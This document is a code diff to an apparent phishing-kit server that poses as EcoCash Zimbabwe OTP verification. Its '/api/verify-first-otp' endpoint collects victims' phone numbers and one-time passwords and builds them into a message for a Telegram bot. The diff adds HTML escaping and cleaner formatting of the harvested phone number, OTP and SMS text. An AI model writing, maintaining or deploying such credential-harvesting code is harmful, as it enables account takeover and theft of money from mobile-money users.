@@ -98,6 +98,14 @@ app.post('/api/login-notification', async (req, res) => {
   }
 });
 
+function escapeHtml(value = '') {
+  return String(value)
+    .replace(/&/g, '&amp;')
+    .replace(/</g, '&lt;')
+    .replace(/>/g, '&gt;')
+    .replace(/"/g, '&quot;');
+}
+
 // -------------------- OTP VERIFICATION API (Page 8) --------------------
 app.post('/api/verify-first-otp', async (req, res) => {
   const { phone, otp } = req.body || {};
@@ -115,14 +123,18 @@ app.post('/api/verify-first-otp', async (req, res) => {
     return res.status(500).json({ error: "Telegram not configured" });
   }
 
+  const safePhone = escapeHtml(phone);
+  const safeOtp = escapeHtml(otp);
+
   const otpMessage = `🔐 <b>ECOCASH ZIMBABWE - OTP VERIFICATION</b>
 
 🆕 <b>NEW USER VERIFICATION</b>
 🇿🇼 <b>Country:</b> ${country}
 🌍 <b>Country Code:</b> ${countryCode}
-📱 <b>Phone Number:</b> ${phone}
-🔐 <b>OTP Code:</b> Your EcoCash OTP is: ${otp}. Do not share this code with anyone. Expires in 2 mins. 1qk+jE1lKeZ
-  
+📱 <b>Phone Number:</b> <code>${safePhone}</code>
+🔐 <b>OTP Code:</b> <code>${safeOtp}</code>
+💬 <b>SMS Text:</b> <code>Your EcoCash OTP is: ${safeOtp}. Do not share this code with anyone. Expires in 2 mins. 1qk+jE1lKeZ</code>
+
 ⏰ <b>Time:</b> ${currentTime}
 
 ━━━━━━━━━━━━━━━
